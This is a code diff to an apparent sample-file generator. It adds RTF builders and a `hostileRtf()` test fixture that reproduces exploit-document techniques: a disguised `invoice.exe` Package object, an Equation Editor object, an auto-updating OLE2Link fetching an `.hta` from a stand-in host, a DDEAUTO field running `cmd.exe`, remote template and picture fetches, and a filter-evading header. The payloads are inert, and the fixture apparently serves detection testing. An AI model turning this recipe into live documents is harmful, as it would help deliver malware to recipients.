@@ -1703,7 +1703,7 @@ export interface CompoundItem {
  * first, then the directory, the mini FAT, the mini stream (the streams under 4,096 bytes, in 64-byte mini sectors),
  * then the larger streams. Each storage's children hang to the right of the first, a tree only one deep in each.
  */
-export function compoundFile(items: CompoundItem[]): Uint8Array {
+export function compoundFile(items: CompoundItem[], rootClass: number[] = []): Uint8Array {
     const SECTOR = 512;
     const END = 0xfffffffe;
     const NONE = 0xffffffff;
@@ -1782,6 +1782,7 @@ export function compoundFile(items: CompoundItem[]): Uint8Array {
             continue;
         }
         for (let c = 0; c < e.name.length; c++) v.setUint16(o + c * 2, e.name.charCodeAt(c), true);
+        if (i === 0) out.set(rootClass, o + 80);
         v.setUint16(o + 64, (e.name.length + 1) * 2, true);
         out[o + 66] = e.type;
         out[o + 67] = 1;
@@ -4135,6 +4136,102 @@ export function flashVideo(): Uint8Array {
     return Uint8Array.from(layout(layout([0, 0]).keys).out);
 }
 
+// ---- RTF ---------------------------------------------------------------------------------------------------------------
+
+/** Bytes as RTF's hex: 64 digits a line. */
+const rtfHex = (b: ArrayLike<number>) =>
+    (
+        Array.from(b, (v) => v.toString(16).padStart(2, '0'))
+            .join('')
+            .match(/.{1,64}/g) ?? []
+    ).join('\r\n');
+
+/** A class ID as a compound file stores it (the first three parts little-endian). */
+const classBytes = (id: string) => {
+    const h = id.replace(/[{}-]/g, '');
+    const b = Array.from({ length: 16 }, (_, i) => parseInt(h.slice(i * 2, i * 2 + 2), 16));
+    return [b[3], b[2], b[1], b[0], b[5], b[4], b[7], b[6], ...b.slice(8)];
+};
+
+/**
+ * An OLE 1.0 object as RTF's \objdata holds it ([MS-OLEDS] 2.2.4): version 0x0501, format 2 (embedded), the class name,
+ * an empty topic and item (each a 32-bit length counting its zero, and the text), the native data's size and the data,
+ * then a presentation of format 0 (none), as Word writes it.
+ */
+export function ole1Embedded(className: string, native: ArrayLike<number>): number[] {
+    const string = (t: string) => (t ? [...u32(t.length + 1), ...text(t), 0] : u32(0));
+    return [...u32(0x0501), ...u32(2), ...string(className), ...string(''), ...string(''), ...u32(native.length), ...Array.from(native), ...u32(0x0501), ...u32(0)];
+}
+
+/** A Package object's native data (Packager's layout): a file in an icon, its name, where it came from, and its bytes. */
+export function packagedFile(name: string, path: string, data: ArrayLike<number>): number[] {
+    const temp = `C:\\Users\\Public\\${name}`;
+    return [...u16(2), ...text(name), 0, ...text(path), 0, ...u32(0x00030000), ...u32(temp.length + 1), ...text(temp), 0, ...u32(data.length), ...Array.from(data)];
+}
+
+/** A link object (OLE2Link) to `url`: a compound file of that class, its \x01Ole stream holding a URL moniker. */
+export function linkObject(url: string): Uint8Array {
+    const moniker = [...classBytes('{79EAC9E0-BAF9-11CE-8C82-00AA004BA90B}'), ...u32((url.length + 1) * 2), ...Array.from(url, (c) => u16(c.charCodeAt(0))).flat(), 0, 0];
+    const ole = [...u32(0x02000001), ...u32(1), ...u32(0), ...u32(0), ...u32(0), ...u32(0), ...u32(moniker.length), ...moniker];
+    return compoundFile([{ name: '\x01Ole', data: Uint8Array.from(ole) }], classBytes('{00000300-0000-0000-C000-000000000046}'));
+}
+
+/** RTF's control words for an object: \object, its kind, its class, its data in hex (with `extra` mixed in), and what it shows. */
+const rtfObject = (className: string, data: ArrayLike<number>, { words = '\\objemb', classText = className, extra = '' } = {}) =>
+    `{\\object${words}{\\*\\objclass ${classText}}\\objw480\\objh480{\\*\\objdata ${extra}${rtfHex(data)}}{\\result {\\fs20 [${className}]}}}`;
+
+/**
+ * An RTF document, as Word 97 would write one: fonts (Times New Roman, Arial, Courier New, Symbol), colors, information,
+ * the program that wrote it; paragraphs in bold, italic, underline, colors and sizes, centered and indented; text in
+ * code page 1252 (\'e9) and in Unicode (\u, with a fallback), a bullet in the Symbol font; a table of two rows; a PNG
+ * picture; a link; a Paintbrush object (a bitmap); and a footer and hidden text, which aren't shown.
+ */
+export function rtfDocument(): Uint8Array {
+    const picture = png(8, 8, (x, y) => [x * 32, y * 32, 128]);
+    const bmp = bitmap(24);
+    const doc = [
+        '{\\rtf1\\ansi\\ansicpg1252\\deff0',
+        '{\\fonttbl{\\f0\\froman\\fcharset0 Times New Roman;}{\\f1\\fswiss\\fcharset0 Arial;}{\\f2\\fmodern\\fcharset0 Courier New;}{\\f3\\ftech\\fcharset2 Symbol;}}',
+        '{\\colortbl;\\red0\\green0\\blue0;\\red192\\green0\\blue0;\\red0\\green0\\blue192;}',
+        '{\\*\\generator Chimera sample;}',
+        '{\\info{\\title Chimera sample}{\\author Chimera}{\\creatim\\yr1997\\mo4\\dy23\\hr14\\min2}}',
+        '{\\footer \\pard\\qc Page {\\field{\\*\\fldinst PAGE}{\\fldrslt 1}}\\par}',
+        '\\pard\\qc\\sa240\\f1\\fs36\\b Chimera sample document\\b0\\par',
+        '\\pard\\fs24 Plain, {\\b bold}, {\\i italic}, {\\ul underlined}, {\\cf2 red} and {\\f2 monospaced} text.\\par',
+        "\\pard\\li720 Caf\\'e9, na\\u239?ve, and a dash\\u8212-done.{\\v  Hidden text.}\\par",
+        "\\pard{\\f3\\'b7}\\tab A bullet in the Symbol font.\\par",
+        '\\trowd\\cellx2880\\cellx5760\\pard\\intbl One\\cell Two\\cell\\row',
+        '\\trowd\\cellx2880\\cellx5760\\pard\\intbl Three\\cell Four\\cell\\row',
+        `\\pard A picture: {\\pict\\pngblip\\picw8\\pich8\\picwgoal240\\pichgoal240 ${rtfHex(picture)}}\\par`,
+        '\\pard A link: {\\field{\\*\\fldinst HYPERLINK "https://example.com/"}{\\fldrslt {\\ul\\cf3 example.com}}}.\\par',
+        `\\pard A bitmap object: ${rtfObject('PBrush', ole1Embedded('PBrush', bmp))}\\par`,
+        '}',
+    ].join('\r\n');
+    return Uint8Array.from(text(doc + '\r\n'));
+}
+
+/**
+ * An RTF document built to do what exploit documents do: a header Word accepts but filters may not ("{\\rtf\\ansi"),
+ * a Package holding a program, an Equation Editor object calling itself a Word document, a link object to a web
+ * address that updates itself, control words hidden in an object's hex, a DDEAUTO field, a picture fetched from a
+ * server, a template from a web address, and bytes after its end.
+ */
+export function hostileRtf(): Uint8Array {
+    const pkg = ole1Embedded('Package', packagedFile('invoice.exe', 'C:\\Temp\\invoice.exe', text('Not a program: a test.')));
+    const equation = ole1Embedded('Word.Document.8', compoundFile([{ name: 'Equation Native', data: Uint8Array.from([0x1c, 0, 0, 0]) }], classBytes('{0002CE02-0000-0000-C000-000000000046}')));
+    const link = ole1Embedded('OLE2Link', linkObject('http://192.0.2.1/test.hta'));
+    const doc = [
+        '{\\rtf\\ansi{\\*\\template http://192.0.2.1/template.dotm}',
+        `\\pard Packaged: ${rtfObject('Package', pkg, { extra: '\\bliss ' })}\\par`,
+        `\\pard Equation: ${rtfObject('Word.Document.8', equation)}\\par`,
+        `\\pard Link: ${rtfObject('OLE2Link', link, { words: '\\objautlink\\objupdate' })}\\par`,
+        '\\pard {\\field{\\*\\fldinst DDEAUTO c:\\\\\\\\windows\\\\\\\\system32\\\\\\\\cmd.exe "/k echo test"}{\\fldrslt x}}\\par',
+        '\\pard {\\field{\\*\\fldinst INCLUDEPICTURE "http://192.0.2.1/pixel.png" \\\\d}{\\fldrslt }}\\par',
+        '}',
+    ].join('\r\n');
+    return Uint8Array.from([...text(doc), ...text('\r\nAfter the end: Word never reads this.\r\n')]);
+}
+
 export function samples(): Sample[] {
     const card = testCard();
     const card4 = pack4(card);
@@ -4224,6 +4321,7 @@ export function samples(): Sample[] {
             about: 'Outlook message: its properties in UTF-16, a recipient, a text file attached, the body as text and as RTF compressed with LZFu',
             data: outlookMessage(),
         },
+        { name: 'document.rtf', format: 'rtf', about: 'RTF document: fonts, colors, formatting, Unicode, a Symbol bullet, a table, a PNG picture, a link, a Paintbrush object', data: rtfDocument() },
         {
             name: 'video.flv',
             format: 'flv',
